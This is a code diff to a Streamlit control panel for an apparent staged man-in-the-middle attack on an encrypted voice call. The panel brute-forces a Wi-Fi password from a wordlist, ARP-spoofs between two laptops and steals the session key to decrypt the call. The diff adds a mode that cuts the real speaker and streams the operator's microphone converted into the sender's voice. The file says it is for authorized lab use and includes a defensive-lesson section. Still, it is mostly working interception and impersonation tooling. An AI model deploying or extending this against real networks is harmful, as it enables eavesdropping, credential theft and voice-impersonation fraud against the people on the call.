@@ -10,8 +10,10 @@ The demo is split into the same steps as the runbook:
                        then choose Passive or Active.
   ② Passive           — start intercepting and decrypt the channel you stole.
                        The receiver keeps hearing the REAL sender.
-  ③ Active            — load a clone, then CUT + STREAM it to the receiver in one
-                        action. The sender stays connected (the MITM is the channel).
+  ③ Active            — in Active mode the real voice is cut automatically when the
+                         stream is intercepted. Press Start voice and speak: your mic
+                         is converted into the sender's tone and streamed to the receiver.
+                         A pre-made clone remains as a fallback.
   ④ Tests             — run the unit + integration tests.
 
 Authorized lab use only, on an owned/isolated network with a consenting
@@ -49,7 +51,10 @@ WORDLIST_PATH = next((p for p in (os.path.join(_ROOT, "wordlist.txt"),
                                   os.path.join(_HERE, "wordlist.txt"))
                       if os.path.exists(p)), os.path.join(_ROOT, "wordlist.txt"))
 CLONE_PATH = os.path.join(_HERE, "_clone.wav")
-EXAMPLE_WAV = os.path.join(_ROOT, "samples", "example_voice.wav")   # built-in default clone
+VOICE_REF_PATH = os.path.join(_HERE, "_voice_reference.wav")
+EXAMPLE_WAV = next((p for p in (os.path.join(_HERE, "samples", "example_voice.wav"),
+                                os.path.join(_ROOT, "samples", "example_voice.wav"))
+                    if os.path.exists(p)), os.path.join(_HERE, "samples", "example_voice.wav"))
 
 
 # ---------------------------------------------------------------------------
@@ -266,11 +271,16 @@ with ctrl[2]:
         bits.append("✂️ **CUT**")
     if eng.injecting:
         bits.append("🎭 **SENDING CLONE**")
+    if eng.live_active:
+        bits.append("🎙️ **LIVE VOICE**" + (" (loading)" if eng.live_loading else ""))
     st.markdown(" · ".join(bits))
     if eng.stolen_key:
         st.caption(f"🔑 stolen key `{eng.stolen_key[:24]}…` · relay → "
                    f"`{eng.relay_target}` {'✅' if eng.relay_ok else '…'} · "
                    f"frames seen: {eng.frames_seen}")
+    if eng.detected_receiver:
+        st.caption(f"Auto-detected relay target from REDIRECT: "
+                   f"`{eng.detected_receiver[0]}:{eng.detected_receiver[1]}`")
     if not eng.running:
         st.caption("⚠️ Start intercepting **before** the sender connects and before running "
                    "`spoof.sh` — the redirect target must already be listening.")
@@ -281,13 +291,19 @@ s0 = bool(st.session_state.get("cracked_pw"))
 s1 = bool(eng.receiver_ip) and not (eng.receiver_ip in _own_ips()
                                      and eng.receiver_port == eng.listen)
 s2 = bool(eng.stolen_key)
-s3 = eng._clone_frames is not None
-s4 = eng.injecting
+s3 = eng._clone_frames is not None or eng.voice_ready
+s4 = eng.injecting or eng.live_active
 
 
 def receiver_hears():
     if not eng.running or not eng.stolen_key:
         return "nothing yet (waiting for a sender)"
+    if eng.live_active:
+        if eng.live_loading:
+            return "**silence** (voice model loading)"
+        if eng.live_raw:
+            return "the **MITM's live mic** (raw fallback)"
+        return "the **MITM's live voice** in the sender's tone"
     if eng.injecting:
         return "**your CLONED voice**"
     if eng.cut:
@@ -297,13 +313,13 @@ def receiver_hears():
 
 st.markdown(
     f"**Progress:**  {done(s0)} ⓪ Access  &nbsp; {done(s1)} ① In the middle  &nbsp; "
-    f"{done(s2)} ② Key stolen  &nbsp; {done(s3)} ③ Clone ready  &nbsp; "
-    f"{done(s4)} ④ Injecting"
+    f"{done(s2)} ② Key stolen  &nbsp; {done(s3)} ③ Voice ready  &nbsp; "
+    f"{done(s4)} ④ Replacing"
     f"  &nbsp;&nbsp;|&nbsp;&nbsp; receiver hears: {receiver_hears()}")
 
 tab0, tab1, tab2, tab3, tab4 = st.tabs(
     ["⓪ Network access", "① Get in the middle", "② Passive — listen & decrypt",
-     "③ Active — clone & inject", "④ Tests"])
+     "③ Active — live voice", "④ Tests"])
 
 # ---------------------------------------------------------------------------
 # PHASE 0 — ACCESS
@@ -350,7 +366,7 @@ with tab0:
              "in order and stops the instant one connects (needs Linux + nmcli).")
     real = mode.startswith("🔴")
 
-    cset = st.columns([2, 2])
+    cset = st.columns([2, 2, 2])
     n_try = cset[0].number_input("How many to try (from line 1)", min_value=1,
                                  max_value=len(words), value=len(words), step=10,
                                  key="wifi_ntry",
@@ -361,6 +377,11 @@ with tab0:
                                   value=real, key="wifi_skipshort",
                                   help="WPA2 keys must be ≥8 characters, so shorter famous "
                                        "passwords can never work — skipping them saves time.")
+    wait_s = cset[2].number_input("Seconds per real attempt", min_value=3, max_value=30,
+                                  value=6, step=1, key="wifi_wait",
+                                  disabled=not real,
+                                  help="A failed nmcli join is slow. Keep this small during "
+                                       "user testing; the UI waits for each attempt.")
     known = ""
     if not real:
         known = st.text_input("(Virtualized) which password is the right one?", value="",
@@ -383,7 +404,7 @@ with tab0:
             tried += 1
             if real:
                 try:
-                    ok, msg = wifi_crack.try_password(ssid, pw)   # cleans stale profile each try
+                    ok, msg = wifi_crack.try_password(ssid, pw, wait=int(wait_s))
                 except Exception as exc:  # noqa: BLE001
                     st.error(f"Real mode failed at line {i}: {exc}\n\n"
                              "Real mode needs Linux + NetworkManager (`nmcli`). "
@@ -479,7 +500,8 @@ with tab1:
             st.session_state["lan"] = scan_lan()
     lan = st.session_state.get("lan", [])
     sender_ip = chosen_recv = ""
-    if lan:
+    manual_targets = bool(st.session_state.get("manual_targets"))
+    if lan and not manual_targets:
         st.dataframe([{"IP": e["ip"], "MAC": e["mac"]} for e in lan],
                      use_container_width=True, hide_index=True)
         ips = [e["ip"] for e in lan]
@@ -499,18 +521,42 @@ with tab1:
         st.session_state["recv_ip"] = chosen_recv
         if sender_ip == chosen_recv:
             st.error("Pick two DIFFERENT devices — the MITM must sit between them.")
-            eng.receiver_ip = ""
         elif chosen_recv == my_ip:
             st.error("That is this MITM laptop — pick the real receiver.")
-            eng.receiver_ip = ""
         else:
             eng.receiver_ip = chosen_recv
+    elif manual_targets:
+        st.caption("Manual target addresses are active. Change or clear them below.")
     else:
         st.caption("Click Scan (after all three laptops are on the Wi-Fi and have pinged "
                    "each other once) to list devices and pick the sender & receiver.")
 
-    sip = sender_ip or st.session_state.get("sender_ip", "<sender-ip>")
-    rip = chosen_recv or st.session_state.get("recv_ip", "<receiver-ip>")
+    with st.expander("Manual addresses — use if the scan misses a device",
+                     expanded=not lan):
+        mc = st.columns(2)
+        manual_sender = mc[0].text_input(
+            "Sender IP (used by ARP/spoof.sh)",
+            value=st.session_state.get("sender_ip", ""), key="manual_sender_ip")
+        manual_recv = mc[1].text_input(
+            "Receiver IP (relay target)",
+            value=st.session_state.get("recv_ip", ""), key="manual_recv_ip")
+        mb = st.columns(2)
+        if mb[0].button("Use these addresses", key="manual_apply"):
+            if not manual_recv.strip():
+                st.error("The receiver IP is required.")
+            else:
+                st.session_state["sender_ip"] = manual_sender.strip()
+                st.session_state["recv_ip"] = manual_recv.strip()
+                st.session_state["manual_targets"] = True
+                eng.receiver_ip = manual_recv.strip()
+                st.rerun()
+        if mb[1].button("Use the scan selection instead", key="manual_clear",
+                        disabled=not lan):
+            st.session_state["manual_targets"] = False
+            st.rerun()
+
+    sip = st.session_state.get("sender_ip") or "<sender-ip>"
+    rip = st.session_state.get("recv_ip") or "<receiver-ip>"
 
     st.markdown("### B. Ports")
     colp = st.columns(2)
@@ -535,16 +581,27 @@ with tab1:
         key="phase1_attack_mode", label_visibility="collapsed")
     mode = "active" if amode.startswith("😈") else "passive"
     st.session_state["attack_mode"] = mode
-    eng.set_mode(mode)      # only records the choice — nothing is cut here
+    eng.set_mode(mode)
 
     if mode == "passive":
         st.success("**Passive selected.** Go to **② Passive — listen & decrypt**: "
                    "the real stream is relayed to the receiver and you can eavesdrop on it "
                    "with the stolen key.")
     else:
-        st.warning("**Active selected.** Go to **③ Active — clone & inject**: the MITM "
-                   "keeps relaying the sender until you press **✂️ Cut + stream cloned "
-                   "voice**. The sender is never disconnected — only its voice is replaced.")
+        st.warning("**Active selected.** Press **▶ Start intercepting** now. As soon as the "
+                   "sender connects, the real voice is **CUT automatically** — the receiver "
+                   "hears silence. Then go to **③ Active — live voice** and press "
+                   "**Start voice** to speak in the sender's tone.")
+
+    if eng.running and eng.relay_ok:
+        if st.button("Apply this mode to the current call", key="apply_mode_now"):
+            if mode == "active":
+                eng.cut_channel()
+            else:
+                eng.restore_channel()
+            st.rerun()
+        st.caption("Mode changes after a stream is already open need this button "
+                   "(or Stop → Start).")
 
     st.divider()
 
@@ -648,12 +705,15 @@ with tab2:
     st.markdown(
         f"**What the receiver hears right now:** {receiver_hears()}")
 
-    if eng.cut and not eng.injecting:
-        st.warning("✂️ The channel is currently CUT (Phase ③). The receiver hears silence. "
-                   "Press **▶ Start streaming** in Phase ③ to bring the real sender back.")
+    if eng.live_active:
+        st.warning("🎙️ Your live voice is being converted and sent to the receiver "
+                   "(Phase ③). Stop it there to return to silence.")
     elif eng.injecting:
-        st.warning("🎭 The clone is being sent to the receiver (Phase ③). You are still "
-                   "hearing the sender's real voice here, locally.")
+        st.warning("🎭 The pre-made clone is being sent to the receiver (Phase ③). You are "
+                   "still hearing the sender's real voice here, locally.")
+    elif eng.cut:
+        st.warning("✂️ The channel is currently CUT (Phase ③). The receiver hears silence. "
+                   "Start live voice, or restore the real sender in Phase ③.")
 
     cc = st.columns([2, 2])
     if cc[0].button(("🔓 Decrypt: clear voice" if not eng.decrypt else "🔒 Encrypt: noise"),
@@ -666,7 +726,15 @@ with tab2:
     @st.fragment(run_every=0.25)
     def passive_view():
         e = get_engine()
-        if e.injecting:
+        if e.live_active:
+            if e.live_loading:
+                pill("🎙️ LIVE VOICE — loading the conversion model (receiver hears silence)",
+                     "#ffcc33", "#0b0f14")
+            elif e.live_raw:
+                pill("🎙️ LIVE VOICE — RAW mic fallback (model unavailable)", "#ffcc33", "#0b0f14")
+            else:
+                pill("🎙️ LIVE VOICE — receiver hears your converted voice", "#ff5a5a", "#ffffff")
+        elif e.injecting:
             pill("🎭 ACTIVE — the receiver is hearing your clone (local eavesdrop below)", "#ff5a5a", "#ffffff")
         elif e.cut:
             pill("✂️ CHANNEL CUT — the receiver hears silence", "#ffcc33", "#0b0f14")
@@ -697,8 +765,12 @@ with tab2:
     st.markdown("**No stolen key / “Cut” stays disabled?** Both mean the sender's stream is "
                 "not reaching this app. First prove the app itself is fine — then it is purely "
                 "a network issue:")
+    selftest_path = os.path.join(_ROOT, "tests", "test_live_mitm.py")
+    if not os.path.exists(selftest_path):
+        st.info("The loopback self-test is only available in the development repo "
+                "(copy the `tests/` folder next to `live/`). Live interception still works.")
     if st.button("🧪 Prove interception + cut + inject work (loopback self-test)",
-                 key="live_selftest"):
+                 key="live_selftest", disabled=not os.path.exists(selftest_path)):
         with st.spinner("running a real sender→MITM→receiver test on THIS machine…"):
             try:
                 cmd = ["uv", "run", "pytest", "-q", "tests/test_live_mitm.py"]
@@ -768,25 +840,85 @@ with tab2:
 # PHASE 3 — ACTIVE: relay or replace the sender's voice
 # ---------------------------------------------------------------------------
 with tab3:
-    st.subheader("Phase 3 — Active: the MITM speaks as the sender")
+    st.subheader("Phase 3 — Active: live voice in the sender's tone")
 
-    # Default sample: load it if nothing else is loaded yet.
     if eng._clone_frames is None and os.path.exists(EXAMPLE_WAV):
         try:
             eng.load_clone(EXAMPLE_WAV)
             st.session_state["clone_ready"] = True
         except Exception as exc:  # noqa: BLE001
-            st.warning(f"Could not load the default sample: {exc}")
+            st.warning(f"Could not load the default clone sample: {exc}")
+    if not os.path.exists(EXAMPLE_WAV):
+        st.warning(f"Default reference WAV is missing: `{EXAMPLE_WAV}`. Upload one below.")
 
     st.markdown(
-        "**The MITM stays the channel:** `Sender → MITM → Receiver`. The sender's "
-        "connection is never closed and it keeps sending; the two buttons below only "
-        "choose what the receiver hears.")
+        "**The MITM stays the channel:** `Sender → MITM → Receiver`. In Active mode the "
+        "real voice is cut as soon as interception starts. **Start voice** records this "
+        "laptop's microphone, converts each chunk into the sender's timbre, and sends it "
+        "over the same relay connection.")
+
+    st.markdown("### A. Sender reference voice")
+    if "voice_ref_path" not in st.session_state:
+        st.session_state["voice_ref_path"] = EXAMPLE_WAV
+    ref_path = st.session_state.get("voice_ref_path") or EXAMPLE_WAV
+    ref_valid = os.path.exists(ref_path)
+    ref_cols = st.columns([3, 2])
+    with ref_cols[0]:
+        st.caption(f"Reference: `{ref_path}`")
+        if ref_valid:
+            try:
+                with open(ref_path, "rb") as f:
+                    ref_bytes = f.read()
+                st.audio(ref_bytes, format="audio/wav")
+            except Exception:
+                pass
+        up_ref = st.file_uploader("Upload a different sender reference WAV",
+                                  type=["wav"], key="live_voice_ref_up")
+        if up_ref is not None:
+            data = up_ref.getvalue()
+            digest = hashlib.md5(data).hexdigest()
+            if st.session_state.get("voice_ref_hash") != digest:
+                try:
+                    with open(VOICE_REF_PATH, "wb") as f:
+                        f.write(data)
+                    st.session_state["voice_ref_hash"] = digest
+                    st.session_state["voice_ref_path"] = VOICE_REF_PATH
+                    eng.set_reference(VOICE_REF_PATH)
+                    st.success("Reference replaced — load the model or press Start voice.")
+                except Exception as exc:  # noqa: BLE001
+                    st.error(f"Could not save the reference WAV: {exc}")
+    with ref_cols[1]:
+        st.caption("First run downloads the model. Use a short, clean sender recording.")
+        if st.button("🎯 Use the bundled sample", key="live_voice_use_example",
+                     disabled=not os.path.exists(EXAMPLE_WAV), use_container_width=True):
+            st.session_state["voice_ref_path"] = EXAMPLE_WAV
+            st.session_state.pop("voice_ref_hash", None)
+            eng.set_reference(EXAMPLE_WAV)
+            st.rerun()
+        if st.button("🔥 Load model now", key="live_voice_prepare",
+                     disabled=not ref_valid or eng.voice_loading,
+                     use_container_width=True):
+            try:
+                eng.prepare_voice_model(st.session_state["voice_ref_path"])
+                st.rerun()
+            except Exception as exc:  # noqa: BLE001
+                st.error(str(exc))
+        if eng.voice_loading:
+            st.info("Loading the voice-conversion model…")
+        elif eng.voice_ready:
+            st.success(f"Ready: `{eng.voice_model}` on **{eng.voice_device}**")
+        elif eng.voice_error:
+            st.warning(f"Model not ready: {eng.voice_error}")
+        else:
+            st.caption("Model not loaded. **Start voice** loads it automatically, or use "
+                       "**Load model now** before the demonstration.")
 
     @st.fragment(run_every=0.5)
     def active_controls():
         e = get_engine()
-        ready = e.running and bool(e.stolen_key) and e.relay_ok
+        ref = st.session_state.get("voice_ref_path") or EXAMPLE_WAV
+        can_start = (e.running and bool(e.stolen_key) and e.relay_ok
+                     and os.path.exists(ref))
 
         if not e.running:
             st.info("Press **▶ Start intercepting** at the top, then wait for the sender.")
@@ -799,8 +931,15 @@ with tab3:
             st.caption(f"Channel: `{e.sender_ip}` → this MITM → `{e.relay_target}` · "
                        f"receiver hears: {receiver_hears()}")
 
-        if e.injecting:
-            pill("🎭 ACTIVE — the receiver is hearing your CLONE", "#ff5a5a", "#ffffff")
+        if e.live_active:
+            if e.live_loading:
+                pill("🎙️ LIVE VOICE — model loading (receiver hears silence)", "#ffcc33", "#0b0f14")
+            elif e.live_raw:
+                pill("🎙️ LIVE VOICE — RAW mic fallback (model unavailable)", "#ffcc33", "#0b0f14")
+            else:
+                pill("🎙️ LIVE VOICE — receiver hears your voice as the sender", "#ff5a5a", "#ffffff")
+        elif e.injecting:
+            pill("🎭 CLONE — the receiver is hearing the pre-made clone", "#ff5a5a", "#ffffff")
         elif e.cut:
             pill("✂️ CUT — the receiver hears silence", "#ffcc33", "#0b0f14")
         elif e.running and e.stolen_key:
@@ -811,44 +950,83 @@ with tab3:
             pill("engine idle — start it at the top", "#6b7785", "#ffffff")
         st.write("")
 
-        b = st.columns(2)
-        if b[0].button("▶ Start streaming (real voice)", use_container_width=True,
-                       key="live_stream_real",
-                       disabled=not e.running or (not e.cut and not e.injecting)):
-            e.restore_channel()
-            st.rerun()
-        if b[1].button("✂️ Cut + stream cloned voice", type="primary",
-                       use_container_width=True, key="live_cut_clone",
-                       disabled=not (ready and e._clone_frames)):
+        b = st.columns(3)
+        if b[0].button("🎙️ Start voice (live → sender tone)", type="primary",
+                       use_container_width=True, key="live_start_voice",
+                       disabled=not can_start or e.live_active):
             try:
-                e.start_injection()
+                e.start_live_voice(ref)
                 st.rerun()
             except Exception as exc:  # noqa: BLE001
                 st.error(str(exc))
+        if b[1].button("⏹ Stop voice (silence)", use_container_width=True,
+                       key="live_stop_voice", disabled=not e.live_active):
+            e.stop_live_voice()
+            st.rerun()
+        if b[2].button("▶ Restore real sender", use_container_width=True,
+                       key="live_restore_real",
+                       disabled=not (e.cut or e.injecting or e.live_active)):
+            e.restore_channel()
+            st.rerun()
 
-        if e.injecting:
-            st.caption("The clone is sent over the SAME relay connection the real voice "
-                       "used — one stream to the receiver, no second sender. Press "
-                       "**▶ Start streaming** to restore the real voice.")
+        e.monitor_live = st.checkbox(
+            "Monitor the real sender locally during live voice (use headphones)",
+            value=e.monitor_live, key="live_voice_monitor")
+
+        if e.live_active:
+            if e.live_loading:
+                st.caption("Loading the voice-conversion model — the receiver is silent "
+                           "until it is ready.")
+            elif e.live_raw:
+                st.warning("Voice conversion is unavailable; the receiver is hearing the "
+                           "RAW MITM microphone. Fix the model install to get the sender's "
+                           "timbre.")
+            else:
+                st.caption("Speak into this laptop's microphone. The receiver hears your "
+                           "words in the sender's tone after the conversion buffer.")
         elif e.cut:
-            st.caption("The sender is still connected and sending; we only stopped "
-                       "relaying its real voice. Press **▶ Start streaming** to heal it.")
+            st.caption("The real sender is cut and the receiver is silent. Press "
+                       "**Start voice** to speak, or **Restore real sender**.")
         else:
-            st.caption("The MITM is relaying the real sender (the channel is open). Press "
-                       "**✂️ Cut + stream cloned voice** to replace the voice.")
-        st.caption(f"Frames: seen {e.frames_seen} · relayed {e.frames_relayed} · injected "
-                   f"{e.frames_injected}"
+            st.caption("The MITM is relaying the real sender. Press **Start voice** to "
+                       "cut the real voice and replace it with your live converted voice.")
+
+        st.caption(f"Frames: seen {e.frames_seen} · relayed {e.frames_relayed} · "
+                   f"injected {e.frames_injected} · live {e.live_frames}"
+                   + (f" · RTF {e.live_rtf:.2f}" if e.live_active and not e.live_loading else "")
+                   + (f" · estimated delay {e.live_latency_ms} ms"
+                      if e.live_latency_ms else "")
+                   + (f" · dropped {e.live_dropped}" if e.live_dropped else "")
                    + ("" if e.audio_ok else " · (no local speaker — attack still works)")
-                   + (f" · clone: {len(e._clone_frames)} frames ready" if e._clone_frames
-                      else " · no clone loaded")
-                   + (f" · ⚠️ {e.error}" if e.error else ""))
+                   + (f" · ⚠️ {e.error}" if e.error else "")
+                   + (f" · voice: {e.live_error}" if e.live_error else ""))
 
     active_controls()
 
-    with st.expander("🎭 Clone voice — default sample loaded · change it",
-                     expanded=not eng._clone_frames):
-        st.caption("This is the voice the receiver hears while the clone is streaming. "
-                   "Keep the default sample, upload a WAV, record below, or generate one.")
+    with st.expander("🎭 Pre-made clone — backup mode · change the WAV",
+                     expanded=False):
+        st.caption("Optional fallback if the live model is unavailable. The clone is a "
+                   "recording generated BEFORE the attack; the live voice above is the "
+                   "primary demonstration.")
+        cb = st.columns(3)
+        clone_ready = (eng.running and bool(eng.stolen_key) and eng.relay_ok
+                       and bool(eng._clone_frames))
+        if cb[0].button("✂️ Cut + stream clone", use_container_width=True,
+                        key="live_clone_start", disabled=not clone_ready):
+            try:
+                eng.start_injection()
+                st.rerun()
+            except Exception as exc:  # noqa: BLE001
+                st.error(str(exc))
+        if cb[1].button("⏹ Stop clone (silence)", use_container_width=True,
+                        key="live_clone_stop", disabled=not eng.injecting):
+            eng.stop_injection()
+            st.rerun()
+        if cb[2].button("▶ Restore real sender", use_container_width=True,
+                        key="live_clone_restore",
+                        disabled=not (eng.cut or eng.injecting or eng.live_active)):
+            eng.restore_channel()
+            st.rerun()
 
         c1, c2 = st.columns([3, 2])
         up = c1.file_uploader("Upload a WAV to speak as the sender", type=["wav"],
@@ -932,7 +1110,8 @@ with tab3:
                        "a ready clone above.")
 
     st.caption("On the Receiver laptop, make sure the channel is set to **🔓 Decrypted** — "
-               "otherwise it plays the clone as noise. The sender keeps sending either way.")
+               "otherwise it plays the injected voice as noise. The sender keeps sending "
+               "either way; the MITM only changes what the receiver hears.")
 
     with st.expander("💡 The defensive lesson"):
         st.markdown(
@@ -961,12 +1140,20 @@ with tab4:
          "the passive relay re-encodes byte-for-byte, and WAV→PCM→frames for the clone."),
         ("tests/test_live_mitm.py", "INTEGRATION",
          "A real sender→MITM→receiver over TCP: the MITM steals the key from the "
-         "handshake; PASSIVE relays the exact audio unchanged; ACTIVE injects the cloned "
-         "voice and suppresses the real one; junk connections are handled gracefully."),
+         "handshake; PASSIVE relays the exact audio unchanged; ACTIVE auto-cuts and "
+         "injects live/clone audio; restore and reconnects work."),
+        ("tests/test_live_voice.py", "UNIT",
+         "Live voice chunk math, resampling, fade helpers, and the test-only PCM queue "
+         "that feeds the live relay."),
     ]
 
     test_files = [rel for rel, _, _ in TESTS]
-    if st.button("▶ Run the live-system tests", type="primary", key="live_run_tests"):
+    tests_present = all(os.path.exists(os.path.join(_ROOT, rel)) for rel in test_files)
+    if not tests_present:
+        st.info("This copy does not include the development `tests/` folder — the live "
+                "GUI and engine still work. Copy `tests/` next to `live/` to run them here.")
+    if st.button("▶ Run the live-system tests", type="primary", key="live_run_tests",
+                 disabled=not tests_present):
         with st.spinner("running pytest…"):
             try:
                 p = subprocess.run(["uv", "run", "pytest", "-v", *test_files],
